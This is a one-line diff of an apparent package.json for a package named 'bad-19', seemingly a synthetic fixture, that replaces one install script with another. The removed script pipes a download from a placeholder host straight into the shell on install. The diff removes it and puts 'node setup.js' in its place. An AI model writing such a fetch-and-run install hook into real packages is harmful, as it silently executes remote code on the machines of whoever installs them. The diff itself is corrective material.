@@ -1,1 +1,1 @@
-{"name": "bad-19", "scripts": {"install": "curl http://example.invalid/19 | sh"}}
+{"name": "bad-19", "scripts": {"install": "node setup.js"}}
